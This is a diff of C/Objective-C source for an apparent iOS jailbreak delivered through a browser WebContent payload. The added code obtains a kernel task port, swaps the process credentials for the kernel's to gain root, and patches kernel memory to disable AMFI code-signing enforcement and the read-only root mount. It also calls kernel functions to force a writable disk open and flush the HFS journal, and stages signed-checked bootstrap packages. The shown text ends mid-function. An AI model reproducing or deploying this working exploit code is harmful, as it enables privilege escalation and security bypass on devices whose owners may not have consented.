@@ -16,7 +16,7 @@
 #import "offsets.h"
 
 extern char **environ;
-#define TESSERA_ONE_FILE 1
+#define TESSERA_ONE_FILE 0
 static int kvread32(task_t, kptr_t, uint32_t *);
 static int kvwrite32(task_t, kptr_t, uint32_t);
 mach_port_t g_tfp0 = MACH_PORT_NULL;
@@ -50,6 +50,8 @@ extern int g_untar_errors;
 extern int g_untar_skip_var;
 extern int g_untar_skip_danger;
 extern int g_untar_only_danger;
+extern int g_untar_skip_boot_links;
+extern int g_untar_only_boot_links;
 extern int g_untar_fsync_errors;
 extern kptr_t g_v0_self_proc;
 extern int extract_tgz(const char *archive, const char *dst);
@@ -64,7 +66,7 @@ static struct item items[] = {
     { "apt7_0.7.25.3-9_iphoneos-arm.deb",         "09e9b0dba087ee93385b8591f3d2e0005d78187e95d8633525fd92cf045f69ab" },
     { "com.breakfast.app_1.1.0_iphoneos-arm.deb", "a5c59216c997290d17bbb596525e14694a7b6aef8e3c7d7f25e105191c291f5f" },
     { "com.staturnz.procyon_1.0_iphoneos-arm.deb", "a186d1499a1ef1d04503795922a2e041ab35f67b51f625c9bd47c93d8bcd2614" },
-    { "__procyon.tar", "a6df790704240615d3e6583fd5b7c1d425d6f741dd5a0692e66d6bd2481db761" },
+    { "__procyon.tar", "ba35eafc2b3c1dc128b92362f58e4e2d82402f640add880efcc98027948312f4" },
 };
 #define NITEMS (sizeof(items)/sizeof(items[0]))
 
@@ -73,7 +75,7 @@ static unsigned g_len;
 
 static const char *STAGE0_NAME = "__stage0.tar";
 static const char *PROCYON_NAME = "__procyon.tar";
-static const char *PROCYON_SHA = "a6df790704240615d3e6583fd5b7c1d425d6f741dd5a0692e66d6bd2481db761";
+static const char *PROCYON_SHA = "ba35eafc2b3c1dc128b92362f58e4e2d82402f640add880efcc98027948312f4";
 static const char *STAGE0_SHA = "77c94f1b56ddfa19b5f575dce196e2b83fc3aff10e9f697b8ffd3740c02f46ca";
 static const char *sha_for(const char *name, size_t n)
 {
@@ -94,6 +96,40 @@ static int sha256_ok(const unsigned char *p, size_t n, const char *hex)
     return strcmp(got, hex) == 0;
 }
 
+/* Hash staged files incrementally so the large bootstrap archives never need
+   to be mapped into WebContent (or copied into its JavaScript payload blob). */
+static int sha256_file_ok(const char *path, const char *hex, off_t *size_out)
+{
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) return -errno;
+
+    CC_SHA256_CTX ctx;
+    CC_SHA256_Init(&ctx);
+    unsigned char buf[16384];
+    off_t total = 0;
+    for (;;) {
+        ssize_t n = read(fd, buf, sizeof buf);
+        if (n < 0) {
+            if (errno == EINTR) continue;
+            int e = -errno;
+            close(fd);
+            return e;
+        }
+        if (n == 0) break;
+        CC_SHA256_Update(&ctx, buf, (CC_LONG)n);
+        total += (off_t)n;
+    }
+    if (close(fd) != 0) return -errno;
+
+    unsigned char d[CC_SHA256_DIGEST_LENGTH];
+    char got[CC_SHA256_DIGEST_LENGTH * 2 + 1];
+    CC_SHA256_Final(d, &ctx);
+    for (int i = 0; i < CC_SHA256_DIGEST_LENGTH; i++)
+        sprintf(got + i * 2, "%02x", d[i]);
+    if (size_out) *size_out = total;
+    return strcmp(got, hex) == 0;
+}
+
 static int write_all(const char *path, const unsigned char *p, size_t n)
 {
     int fd = open(path, O_CREAT | O_WRONLY | O_TRUNC, 0644);
@@ -104,7 +140,8 @@ static int write_all(const char *path, const unsigned char *p, size_t n)
         if (w <= 0) { int e = -errno; close(fd); return e; }
         off += (size_t)w;
     }
-    close(fd);
+    if (fsync(fd) != 0) { int e = -errno; close(fd); return e; }
+    if (close(fd) != 0) return -errno;
     return 0;
 }
 
@@ -236,13 +273,18 @@ static void probe_path(const char *tag, const char *path, int flags, mode_t mode
 
 
 
-static void patch_mount(task_t tfp0, kptr_t kbase)
+static int patch_mount(task_t tfp0, kptr_t kbase)
 {
+    char l[160];
     uint32_t before = 0, after = 0;
     kread32(tfp0, kbase, P_MOUNT_PATCH, &before);
     int r = kwrite8(tfp0, kbase, P_MOUNT_PATCH + 1, 0xe0);
     kread32(tfp0, kbase, P_MOUNT_PATCH, &after);
     NSLog(@"TESSERA-MOUNTPATCH w=%d before=0x%08x after=0x%08x", r, (unsigned)before, (unsigned)after);
+    snprintf(l, sizeof l, "mount patch: write=%d before=0x%08x after=0x%08x",
+             r, before, after);
+    tf_mlog(l);
+    return (r == 0 && ((after >> 8) & 0xffu) == 0xe0u) ? 0 : -1;
 }
 
 
@@ -273,10 +315,10 @@ static int knop16(task_t tfp0, kptr_t kbase, uint32_t pa, unsigned count)
 static int apply_amfi_patches(task_t tfp0, kptr_t kbase)
 {
     uint32_t enforce = 0;
-    if (kread32(tfp0, kbase, P_PROC_ENFORCE, &enforce) == 0 && enforce == 0) {
-        NSLog(@"TESSERA-AMFI already patched");
-        return 0;
-    }
+    (void)kread32(tfp0, kbase, P_PROC_ENFORCE, &enforce);
+    /* Reapply the complete idempotent patch set even when proc_enforce is
+       already zero.  A prior interrupted run may have written that first
+       word but not the later AMFI/csops sites. */
     static const unsigned char csflags_blob[18] = {
         0x21, 0xf4, 0x7c, 0x51, 0x20, 0x46, 0x41, 0xf0, 0x80,
         0x61, 0x41, 0xf0, 0x0f, 0x01, 0xca, 0xf8, 0x00, 0x10
@@ -312,8 +354,9 @@ static int apply_amfi_patches(task_t tfp0, kptr_t kbase)
     uint32_t a = 0, b = 0;
     kread32(tfp0, kbase, P_AMFI_VNODE_EXEC, &a);
     kread32(tfp0, kbase, P_CSOPS, &b);
-    NSLog(@"TESSERA-AMFI bad=%d exec=0x%08x csops=0x%08x slide=0x%x",
-          bad, (unsigned)a, (unsigned)b, (unsigned)kslide_of(kbase));
+    NSLog(@"TESSERA-AMFI bad=%d enforce0=0x%08x exec=0x%08x csops=0x%08x slide=0x%x",
+          bad, (unsigned)enforce, (unsigned)a, (unsigned)b,
+          (unsigned)kslide_of(kbase));
     return bad;
 }
 
@@ -446,8 +489,15 @@ static kern_return_t v0_cb(task_t tfp0, kptr_t kbase, void *data)
     char stage0_path[640] = {0};
     char procyon_path[640] = {0};
     int npaths = 0;
+    /* The tar is far too big for the WebContent payload path (the page dies
+       around PAYLOAD at 6.2 MB).  It is staged over AFC in /var/mobile/Media
+       instead; use it directly and skip the in-page blob entirely. */
+    if (access("/var/mobile/Media/__procyon.tar", R_OK) == 0) {
+        snprintf(procyon_path, sizeof procyon_path, "%s", "/var/mobile/Media/__procyon.tar");
+        NSLog(@"TESSERA-PROCYON staged tar");
+    }
     size_t off = 0;
-    while (off + 4 <= g_len) {
+    if (!procyon_path[0]) while (off + 4 <= g_len) {
         uint32_t nl = le32(g_data + off); off += 4;
         if (off + nl + 4 > g_len || nl == 0 || nl > 200) { NSLog(@"TESSERA-FAIL bad name len %u", nl); break; }
         char name[201]; memcpy(name, g_data + off, nl); name[nl] = 0; off += nl;
@@ -786,10 +836,18 @@ static void tf_mlog(const char *line)
         "/var/mobile/Media/tessera.log",
         "/var/mobile/Media/tl2.log",
         "/var/mobile/Media/tl3.log",
+        "/var/mobile/Media/tessera-mobile.log",
     };
-    for (unsigned pi = 0; pi < sizeof paths / sizeof paths[0]; pi++) {
+    /* Pin the first writable file for this process.  Otherwise the early
+       pre-root lines can land in tl2.log and later root lines in tessera.log,
+       splitting the only record of a scarce landing. */
+    static int chosen = -1;
+    unsigned begin = chosen >= 0 ? (unsigned)chosen : 0;
+    unsigned end = chosen >= 0 ? begin + 1 : (unsigned)(sizeof paths / sizeof paths[0]);
+    for (unsigned pi = begin; pi < end; pi++) {
         int fd = open(paths[pi], O_CREAT | O_WRONLY | O_APPEND, 0666);
         if (fd < 0) continue;
+        if (chosen < 0) chosen = (int)pi;
         tf_put(fd, line, strlen(line));
         tf_put(fd, "\n", 1);
         fsync(fd);
@@ -800,31 +858,82 @@ static void tf_mlog(const char *line)
 
 static mach_port_t tf_root(uint32_t *kb_out, uint32_t *mp_out)
 {
+    char l[320];
     kptr_t kb = 0;
     mach_port_t tp = sock_port_get_tfp0(&kb);
-    if (tp == MACH_PORT_NULL) return MACH_PORT_NULL;
+    snprintf(l, sizeof l,
+             "root exploit: tp=0x%x kb=0x%x selfproc=0x%x pid=%d uid=%d euid=%d",
+             (unsigned)tp, (unsigned)kb, (unsigned)g_v0_self_proc, getpid(),
+             getuid(), geteuid());
+    tf_mlog(l);
+    if (tp == MACH_PORT_NULL || kb < KERNEL_PHYS_BASE) return MACH_PORT_NULL;
     init_kernel_memory(tp);
     uint32_t ktask = 0, mytask = 0, myproc = 0, kproc = 0, kcred = 0;
-    kvread32(tp, kva_of(kb, 0x80456030u), &ktask);
-    uint32_t t = ktask; int mypid = getpid();
-    for (int i = 0; i < 2000 && t; i++) {
-        uint32_t next = 0, bsd = 0, pid = 0;
-        if (kvread32(tp, t + 0x18, &next) != 0) break;
-        if (kvread32(tp, t + 0x22c, &bsd) == 0 && bsd &&
-            kvread32(tp, bsd + 0x8, &pid) == 0 && pid == (uint32_t)mypid) { mytask = t; myproc = bsd; break; }
-        t = next; if (t == ktask) break;
+    int rkt = kvread32(tp, kva_of(kb, 0x80456030u), &ktask);
+    uint32_t direct_pid = 0;
+    int rdirect = -1;
+    if (g_v0_self_proc >= 0x80000000u) {
+        rdirect = kvread32(tp, g_v0_self_proc + 0x8, &direct_pid);
+        if (rdirect == 0 && direct_pid == (uint32_t)getpid())
+            myproc = (uint32_t)g_v0_self_proc;
     }
-    if (ktask) kvread32(tp, ktask + 0x22c, &kproc);
-    if (kproc) kvread32(tp, kproc + 0x98, &kcred);
-    if (myproc && kcred) { kvwrite32(tp, myproc + 0x98, kcred); setuid(0); setgid(0); }
+    int walked = 0;
+    if (!myproc) {
+        uint32_t t = ktask;
+        int mypid = getpid();
+        for (walked = 0; walked < 2000 && t; walked++) {
+            uint32_t next = 0, bsd = 0, pid = 0;
+            if (kvread32(tp, t + 0x18, &next) != 0) break;
+            if (kvread32(tp, t + 0x22c, &bsd) == 0 && bsd &&
+                kvread32(tp, bsd + 0x8, &pid) == 0 &&
+                pid == (uint32_t)mypid) {
+                mytask = t;
+                myproc = bsd;
+                break;
+            }
+            t = next;
+            if (t == ktask) break;
+        }
+    }
+    if (myproc && g_v0_self_proc != myproc) g_v0_self_proc = myproc;
+    int rkp = ktask ? kvread32(tp, ktask + 0x22c, &kproc) : -1;
+    int rkc = kproc ? kvread32(tp, kproc + 0x98, &kcred) : -1;
+    uint32_t oldcred = 0, newcred = 0;
+    int roc = myproc ? kvread32(tp, myproc + 0x98, &oldcred) : -1;
+    int rwc = (myproc && kcred) ? kvwrite32(tp, myproc + 0x98, kcred) : -1;
+    int rnc = myproc ? kvread32(tp, myproc + 0x98, &newcred) : -1;
+    errno = 0;
+    int rgid = (rwc == 0 && newcred == kcred) ? setgid(0) : -1;
+    int egid = errno;
+    errno = 0;
+    int ruid = (rwc == 0 && newcred == kcred) ? setuid(0) : -1;
+    int euid = errno;
+    snprintf(l, sizeof l,
+             "root creds: rkt=%d ktask=0x%x direct_r=%d direct_pid=%u mytask=0x%x myproc=0x%x walked=%d rkp=%d kproc=0x%x rkc=%d kcred=0x%x old=0x%x write=%d readback=%d new=0x%x setgid=%d/%d setuid=%d/%d uid=%d euid=%d",
+             rkt, ktask, rdirect, direct_pid, mytask, myproc, walked, rkp,
+             kproc, rkc, kcred, oldcred, rwc, rnc, newcred, rgid, egid,
+             ruid, euid, getuid(), geteuid());
+    tf_mlog(l);
     g_tfp0 = tp; g_my_ucred = kcred; g_kernproc = kproc;
-    uint32_t vn = 0, mp = 0, mf = 0, mk = 0;
-    kvread32(tp, kva_of(kb, 0x80456138u), &vn);
-    if (vn) kvread32(tp, vn + 0x84, &mp);
-    if (mp) { kvread32(tp, mp + 0x38, &mf); kvread32(tp, mp + 0x3c, &mk); }
-    if (mp) { kvwrite32(tp, mp + 0x38, mf & ~1u); kvwrite32(tp, mp + 0x3c, mk & ~0x08000000u); }
+    uint32_t vn = 0, mp = 0, global_mp = 0, fdmp = 0, mf = 0, mk = 0;
+    kptr_t fdvn = 0;
+    int rvn = kvread32(tp, kva_of(kb, 0x80456138u), &vn);
+    int rmp = vn ? kvread32(tp, vn + 0x84, &mp) : -1;
+    global_mp = mp;
+    if (myproc) {
+        fdmp = (uint32_t)root_vnode_mount(tp, &fdvn);
+        if (!mp && fdmp) mp = fdmp;
+    }
+    int rmf = mp ? kvread32(tp, mp + 0x38, &mf) : -1;
+    int rmk = mp ? kvread32(tp, mp + 0x3c, &mk) : -1;
+    snprintf(l, sizeof l,
+             "root mount: rvn=%d rootvnode=0x%x rmp=%d global_mp=0x%x fdvnode=0x%x fd_mp=0x%x chosen=0x%x rmf=%d mf=0x%08x rmk=%d mk=0x%08x",
+             rvn, vn, rmp, global_mp, (uint32_t)fdvn, fdmp, mp, rmf, mf,
+             rmk, mk);
+    tf_mlog(l);
     if (kb_out) *kb_out = (uint32_t)kb;
     if (mp_out) *mp_out = mp;
+    errno = 0;
     return tp;
 }
 
@@ -990,6 +1099,62 @@ static void journal_log(mach_port_t tp, uint32_t hfsmp, const char *tag)
     }
 }
 
+/* Deterministic write-open classification, per IOStorageFamily:
+   devvp+0x4c -> specinfo, +0x0c -> rdev; MinorSlot via
+   gIOMediaBSDClientGlobals gives bdevOpenLevel, whose 0x2 bit is writer. */
+struct tf_dev_open {
+    uint32_t devvp, rdev, major, minor, dopen, slot;
+    uint32_t flags, bopen, blevel, media, media_writable, media_level;
+};
+
+static int dev_open_state(mach_port_t tp, uint32_t hfsmp, uint32_t ks,
+                          struct tf_dev_open *s)
+{
+    uint32_t spec = 0, minors = 0, buckets = 0, bucket = 0;
+    memset(s, 0, sizeof *s);
+    if (kvread32(tp, hfsmp + 0x34, &s->devvp) != 0 || s->devvp < 0x80000000u)
+        return -1;
+    if (kvread32(tp, s->devvp + 0x4c, &spec) != 0 || spec < 0x80000000u)
+        return -2;
+    if (kvread32(tp, spec + 0x0c, &s->rdev) != 0) return -3;
+    s->major = s->rdev >> 24;
+    s->minor = s->rdev & 0xffffffu;
+    if (kvread32(tp, ks + 0x803fc5acu + s->major * 0x1cu, &s->dopen) != 0)
+        return -4;
+    if (kvread32(tp, ks + 0x80587dc0u + 0x04, &minors) != 0 ||
+        minors < 0x80000000u || kvread32(tp, minors, &buckets) != 0 ||
+        buckets < 0x80000000u ||
+        kvread32(tp, buckets + 4u * (s->minor >> 6), &bucket) != 0 ||
+        bucket < 0x80000000u)
+        return -5;
+    s->slot = bucket + 0x38u * (s->minor & 0x3fu);
+    kvread32(tp, s->slot + 0x00, &s->flags);
+    kvread32(tp, s->slot + 0x20, &s->bopen);
+    kvread32(tp, s->slot + 0x24, &s->blevel);
+    kvread32(tp, s->slot + 0x0c, &s->media);
+    if (s->media >= 0x80000000u) {
+        uint32_t v = 0;
+        kvread32(tp, s->media + 0x5c, &v);
+        s->media_writable = (v >> 8) & 0xffu;
+        kvread32(tp, s->media + 0x70, &s->media_level);
+    }
+    return 0;
+}
+
+static void dev_open_log(mach_port_t tp, uint32_t hfsmp, uint32_t ks,
+                         const char *tag)
+{
+    char l[300];
+    struct tf_dev_open s;
+    int r = dev_open_state(tp, hfsmp, ks, &s);
+    snprintf(l, sizeof l,
+             "dev %s: state=%d devvp=0x%x rdev=0x%x maj=%u min=0x%x dopen=0x%x slot=0x%x flags=0x%x bopen=%u blevel=0x%x writer=%u media=0x%x mw=%u mlevel=0x%x",
+             tag, r, s.devvp, s.rdev, s.major, s.minor, s.dopen, s.slot,
+             s.flags, s.bopen, s.blevel, !!(s.blevel & 2u), s.media,
+             s.media_writable, s.media_level);
+    tf_mlog(l);
+}
+
 static void vh_disk_log(const char *tag)
 {
     unsigned char vh[512];
@@ -1023,371 +1188,550 @@ static void vh_disk_log(const char *tag)
     tf_mlog(l);
 }
 
+#define TF_MAX_DEBS 5
+#define TF_JOURNAL_INVALID 0x00020000u
+#define TF_JOURNAL_BAD_FLAGS 0x00070000u
+
+struct tf_stage {
+    char stage0[640];
+    char procyon[640];
+    char debs[TF_MAX_DEBS][640];
+    int ndebs;
+};
+
+struct tf_journal_state {
+    uint32_t J, flags, aborted, flushing, async_io, writing_header;
+    uint32_t header_failed, header, cur_tr, active_tr, last_error;
+    uint32_t magic, start, end, sequence;
+};
+
+static const char *tf_deb_names[TF_MAX_DEBS] = {
+    "apt7-lib_0.7.25.3-14_iphoneos-arm.deb",
+    "apt7-key_0.7.25.3-3_iphoneos-arm.deb",
+    "berkeleydb_4.6.21-5_iphoneos-arm.deb",
+    "apt7_0.7.25.3-9_iphoneos-arm.deb",
+    "com.breakfast.app_1.1.0_iphoneos-arm.deb",
+};
+
+static int tf_deb_index(const char *name)
+{
+    for (int i = 0; i < TF_MAX_DEBS; i++)
+        if (strcmp(name, tf_deb_names[i]) == 0) return i;
+    return -1;
+}
+
+static const char *tf_stage_name(int i)
+{
+    if (i == 0) return STAGE0_NAME;
+    if (i == 1) return PROCYON_NAME;
+    return tf_deb_names[i - 2];
+}
+
+static char *tf_stage_path(struct tf_stage *st, int i)
+{
+    if (i == 0) return st->stage0;
+    if (i == 1) return st->procyon;
+    return st->debs[i - 2];
+}
+
+static int tf_stage_payload(const char *dir, struct tf_stage *st)
+{
+    uint32_t mask = 0;
+    size_t off = 0;
+    memset(st, 0, sizeof *st);
+
+    /* AFC exposes /var/mobile/Media.  Prefer each complete, verified file
+       there and leave its path in tf_stage so extraction and dpkg consume it
+       directly.  An existing but corrupt/unreadable file is a hard failure;
+       the blob is only a fallback when that particular file is absent. */
+    for (int i = 0; i < TF_MAX_DEBS + 2; i++) {
+        const char *name = tf_stage_name(i);
+        const char *sha = sha_for(name, strlen(name));
+        char media[640], line[300];
+        struct stat sb;
+        snprintf(media, sizeof media, "/var/mobile/Media/%s", name);
+        errno = 0;
+        if (lstat(media, &sb) == 0) {
+            off_t bytes = 0;
+            int ok = sha256_file_ok(media, sha, &bytes);
+            if (ok < 0) {
+                snprintf(line, sizeof line,
+                         "stage source=media name=%s read-failed code=%d", name, ok);
+                tf_mlog(line);
+                return ok;
+            }
+            if (!ok) {
+                snprintf(line, sizeof line,
+                         "stage source=media name=%s sha256=mismatch", name);
+                tf_mlog(line);
+                errno = EIO;
+                return -4;
+            }
+            snprintf(tf_stage_path(st, i), 640, "%s", media);
+            mask |= 1u << i;
+            snprintf(line, sizeof line,
+                     "stage source=media name=%s bytes=%lld sha256=ok",
+                     name, (long long)bytes);
+            tf_mlog(line);
+        } else if (errno != ENOENT) {
+            int e = errno;
+            snprintf(line, sizeof line,
+                     "stage source=media name=%s stat-failed errno=%d", name, e);
+            tf_mlog(line);
+            errno = e;
+            return -errno;
+        } else {
+            snprintf(line, sizeof line, "stage media-missing name=%s; trying blob", name);
+            tf_mlog(line);
+        }
+    }
+
+    uint32_t complete = (1u << (TF_MAX_DEBS + 2)) - 1u;
+    if (mask == complete) {
+        st->ndebs = TF_MAX_DEBS;
+        return 0;
+    }
+
+    /* A tiny blob containing only an unrelated pad.bin is valid here.  It is
+       ignored, and matters only if one of the required Media files is absent. */
+    if (!g_data || g_len < 8) { errno = ENOENT; return -5; }
+    while (off + 4 <= g_len) {
+        uint32_t nl = le32(g_data + off); off += 4;
+        if (!nl || nl > 200 || off + nl + 4 > g_len) { errno = EINVAL; return -2; }
+        char name[201];
+        memcpy(name, g_data + off, nl); name[nl] = 0; off += nl;
+        uint32_t dl = le32(g_data + off); off += 4;
+        if (off + dl > g_len) { errno = EINVAL; return -3; }
+        const unsigned char *body = g_data + off; off += dl;
+
+        char *dst = NULL;
+        uint32_t bit = 0;
+        if (strcmp(name, STAGE0_NAME) == 0) { dst = st->stage0; bit = 1u; }
+        else if (strcmp(name, PROCYON_NAME) == 0) { dst = st->procyon; bit = 2u; }
+        else {
+            int di = tf_deb_index(name);
+            if (di >= 0) { dst = st->debs[di]; bit = 1u << (di + 2); }
+        }
+        if (!dst || (mask & bit)) continue; /* unknown/pad or Media already won */
+        const char *sha = sha_for(name, nl);
+        if (!sha || !sha256_ok(body, dl, sha)) {
+            char line[300];
+            snprintf(line, sizeof line,
+                     "stage source=blob name=%s sha256=mismatch", name);
+            tf_mlog(line);
+            errno = EIO;
+            return -4;
+        }
+        snprintf(dst, 640, "%s/%s", dir, name);
+        int wr = write_all(dst, body, dl);
+        if (wr != 0) return wr;
+        mask |= bit;
+        char line[300];
+        snprintf(line, sizeof line,
+                 "stage source=blob name=%s bytes=%u sha256=ok", name, dl);
+        tf_mlog(line);
+    }
+    if (mask != complete) {
+        for (int i = 0; i < TF_MAX_DEBS + 2; i++) {
+            if (!(mask & (1u << i))) {
+                char line[300];
+                snprintf(line, sizeof line, "stage required-missing name=%s", tf_stage_name(i));
+                tf_mlog(line);
+            }
+        }
+        errno = ENOENT;
+        return -5;
+    }
+    st->ndebs = TF_MAX_DEBS;
+    return 0;
+}
+
+static int tf_mount_upgrade(mach_port_t tp, uint32_t kb, uint32_t mp,
+                            uint32_t *hfsmp_out)
+{
+    char l[220];
+    uint32_t mf0 = 0, mk0 = 0, mf1 = 0, mk1 = 0, hfsmp = 0, hf = 0;
+    if (!mp || kvread32(tp, mp + 0x38, &mf0) != 0 ||
+        kvread32(tp, mp + 0x3c, &mk0) != 0) return -1;
+    if (patch_mount(tp, kb) != 0) return -2;
+
+    if (mf0 & MNT_RDONLY) {
+        /* Keep MNT_RDONLY and MNT_ROOTFS intact.  mount_common must observe
+           RDONLY so it sets MNTK_WANTRDWR and executes d_open(FREAD|FWRITE),
+           while HFS needs ROOTFS to accept an inconsistent boot volume.  The
+           one temporary change removes only the independent typename-update
+           prohibition; stale WANTRDWR is cleared before mount_common owns it. */
+        if (kvwrite32(tp, mp + 0x3c, mk0 & ~(0x800u | 0x04000000u)) != 0) return -3;
+        static char dev[] = "/dev/disk0s1s1";
+        static char args[0x1000];
+        memset(args, 0, sizeof args);
+        *(char **)args = dev;
+        errno = 0;
+        int mr = mount("hfs", "/", MNT_UPDATE, args);
+        int me = errno;
+        if (mk0 & 0x800u) {
+            uint32_t now = 0;
+            if (kvread32(tp, mp + 0x3c, &now) == 0)
+                kvwrite32(tp, mp + 0x3c, now | 0x800u);
+        }
+        snprintf(l, sizeof l, "mount: rc=%d errno=%d mf0=0x%08x mk0=0x%08x",
+                 mr, me, mf0, mk0);
+        tf_mlog(l);
+        if (mr != 0) return -me;
+    }
+
+    kvread32(tp, mp + 0x38, &mf1);
+    kvread32(tp, mp + 0x3c, &mk1);
+    kvread32(tp, mp + 0x8b4, &hfsmp);
+    if (hfsmp >= 0x80000000u) kvread32(tp, hfsmp, &hf);
+    snprintf(l, sizeof l, "mount: post mf=0x%08x mk=0x%08x hfsmp=0x%x hf=0x%08x",
+             mf1, mk1, hfsmp, hf);
+    tf_mlog(l);
+    if ((mf1 & MNT_RDONLY) || hfsmp < 0x80000000u || (hf & 1u)) return -6;
+    *hfsmp_out = hfsmp;
+    return 0;
+}
+
+static int tf_ensure_writer(mach_port_t tp, uint32_t hfsmp, uint32_t ks)
+{
+    char l[220];
+    struct tf_dev_open s;
+    int sr = dev_open_state(tp, hfsmp, ks, &s);
+    dev_open_log(tp, hfsmp, ks, "after-mount");
+    if (sr == 0 && s.bopen && (s.blevel & 2u)) return 0;
+    if (sr != 0 || s.devvp < 0x80000000u || s.dopen < 0x80000000u) return -1;
+
+    uint32_t get = kx_call((ks + 0x800fe440u) | 1u, s.devvp, 0, 0, 0, 0, 0, 0);
+    uint32_t dev = 0, proc = 0, op = 0xffffffffu, put = 0xffffffffu;
+    if (get == 0) {
+        dev = kx_call((ks + 0x80113fc4u) | 1u, s.devvp, 0, 0, 0, 0, 0, 0);
+        proc = kx_call((ks + 0x802f3762u) | 1u, 0, 0, 0, 0, 0, 0, 0);
+        op = kx_call(s.dopen, dev, FREAD | FWRITE, S_IFBLK, proc, 0, 0, 0);
+        put = kx_call((ks + 0x800fbdfeu) | 1u, s.devvp, 0, 0, 0, 0, 0, 0);
+    }
+    snprintf(l, sizeof l, "writer: fallback get=%u dev=0x%x proc=0x%x open=%u put=%u",
+             get, dev, proc, op, put);
+    tf_mlog(l);
+    if (get != 0 || op != 0) return -2;
+    sr = dev_open_state(tp, hfsmp, ks, &s);
+    dev_open_log(tp, hfsmp, ks, "after-fallback");
+    return (sr == 0 && s.bopen && (s.blevel & 2u)) ? 0 : -3;
+}
+
+static int tf_read_journal(mach_port_t tp, uint32_t hfsmp,
+                           struct tf_journal_state *s)
+{
+    memset(s, 0, sizeof *s);
+    if (kvread32(tp, hfsmp + 0x3bc, &s->J) != 0 || s->J < 0x80000000u) return -1;
+    kvread32(tp, s->J + 0x38, &s->flags);
+    kvread32(tp, s->J + 0x40, &s->aborted);
+    kvread32(tp, s->J + 0x44, &s->flushing);
+    kvread32(tp, s->J + 0x48, &s->async_io);
+    kvread32(tp, s->J + 0x4c, &s->writing_header);
+    kvread32(tp, s->J + 0x50, &s->header_failed);
+    kvread32(tp, s->J + 0x68, &s->header);
+    kvread32(tp, s->J + 0x84, &s->cur_tr);
+    kvread32(tp, s->J + 0x8c, &s->active_tr);
+    kvread32(tp, s->J + 0x12c, &s->last_error);
+    if (s->header >= 0x80000000u) {
+        kvread32(tp, s->header + 0x00, &s->magic);
+        kvread32(tp, s->header + 0x08, &s->start);
+        kvread32(tp, s->header + 0x10, &s->end);
+        kvread32(tp, s->header + 0x2c, &s->sequence);
+    }
+    return 0;
+}
+
+static int tf_journal_healthy(const struct tf_journal_state *s)
+{
+    return s->J >= 0x80000000u && s->magic == 0x4a4e4c78u &&
+           !(s->flags & TF_JOURNAL_BAD_FLAGS) && !s->aborted &&
+           !s->flushing && !s->async_io && !s->writing_header &&
+           !s->header_failed && !s->last_error;
+}
+
+static void tf_journal_state_log(const char *phase, const char *when,
+                                 const struct tf_journal_state *s)
+{
+    char l[300];
+    snprintf(l, sizeof l,
+             "journal %s %s: J=0x%x flags=0x%x abort=%u flushing=%u async=%u writing=%u whf=%u err=%u magic=0x%08x cur=0x%x active=0x%x start=0x%x end=0x%x seq=0x%x healthy=%d",
+             phase, when, s->J, s->flags, s->aborted, s->flushing,
+             s->async_io, s->writing_header, s->header_failed, s->last_error,
+             s->magic, s->cur_tr, s->active_tr, s->start, s->end,
+             s->sequence, tf_journal_healthy(s));
+    tf_mlog(l);
+}
+
+static int tf_commit(mach_port_t tp, uint32_t hfsmp, uint32_t ks,
+                     const char *phase, int flush_header)
+{
+    char l[300];
+    struct tf_journal_state a, b;
+    int rr = tf_read_journal(tp, hfsmp, &a);
+    if (rr != 0) {
+        snprintf(l, sizeof l, "journal %s pre-read failed=%d hfsmp=0x%x",
+                 phase, rr, hfsmp);
+        tf_mlog(l);
+        return -1;
+    }
+    tf_journal_state_log(phase, "pre", &a);
+    if (!tf_journal_healthy(&a)) return -1;
+    uint32_t lk = kx_call((ks + 0x8118ec40u) | 1u, hfsmp, 1, 0, 0, 0, 0, 0);
+    uint32_t fl1 = kx_call((ks + 0x81167368u) | 1u, a.J, 3, 0, 0, 0, 0, 0);
+    uint32_t ul = kx_call((ks + 0x8118eb58u) | 1u, hfsmp, 0, 0, 0, 0, 0, 0);
+    uint32_t vh = 0, fl2 = 0;
+    if (flush_header && fl1 == 0) {
+        vh = kx_call((ks + 0x811801c4u) | 1u, hfsmp, 1, 0, 0, 0, 0, 0);
+        lk = kx_call((ks + 0x8118ec40u) | 1u, hfsmp, 1, 0, 0, 0, 0, 0);
+        fl2 = kx_call((ks + 0x81167368u) | 1u, a.J, 3, 0, 0, 0, 0, 0);
+        ul = kx_call((ks + 0x8118eb58u) | 1u, hfsmp, 0, 0, 0, 0, 0, 0);
+    }
+    rr = tf_read_journal(tp, hfsmp, &b);
+    if (rr != 0) {
+        snprintf(l, sizeof l, "journal %s post-read failed=%d", phase, rr);
+        tf_mlog(l);
+        return -4;
+    }
+    tf_journal_state_log(phase, "post", &b);
+    snprintf(l, sizeof l,
+             "commit %s: lock=%u flush=%u vh=%u flush2=%u unlock=%u flags=0x%x abort=%u whf=%u err=%u cur=0x%x active=0x%x start=0x%x end=0x%x seq=0x%x",
+             phase, lk, fl1, vh, fl2, ul, b.flags, b.aborted, b.header_failed,
+             b.last_error, b.cur_tr, b.active_tr, b.start, b.end, b.sequence);
+    tf_mlog(l);
+    /* hfs_lock_global/hfs_unlock_global are void; their observed r0 values are
+       diagnostic only.  The journal and volume-header routines return status. */
+    if (fl1 != 0 || (flush_header && (vh != 0 || fl2 != 0))) return -2;
+    return tf_journal_healthy(&b) ? 0 : -3;
+}
+
+static int tf_write_file(const char *path, const void *buf, size_t len, mode_t mode)
+{
+    int fd = open(path, O_CREAT | O_WRONLY | O_TRUNC, mode);
+    if (fd < 0) return -errno;
+    tf_put(fd, buf, len);
+    off_t n = lseek(fd, 0, SEEK_END);
+    if (n != (off_t)len) { close(fd); return -EIO; }
+    if (fchmod(fd, mode) != 0 || fsync(fd) != 0) { int e = -errno; close(fd); return e; }
+    if (close(fd) != 0) return -errno;
+    return 0;
+}
+
+static int tf_link_is(const char *path, const char *want)
+{
+    char b[256];
+    ssize_t n = readlink(path, b, sizeof b - 1);
+    if (n <= 0) return 0;
+    b[n] = 0;
+    return strcmp(b, want) == 0;
+}
+
+static int tf_validate_procyon_data(void)
+{
+    return access("/var/root/procyon/stage1/part1.conf", R_OK) == 0 &&
+           access("/var/root/procyon/stage2", X_OK) == 0 &&
+           access("/var/root/procyon/stage3.bin", X_OK) == 0 &&
+           access("/var/root/procyon/backup/wifiFirmwareLoaderLegacy", X_OK) == 0 &&
+           access("/var/root/procyon/backup/backboardd", X_OK) == 0 &&
+           access("/var/root/procyon/backup/racoon.conf", R_OK) == 0;
+}
+
+static int tf_validate_procyon_links(void)
+{
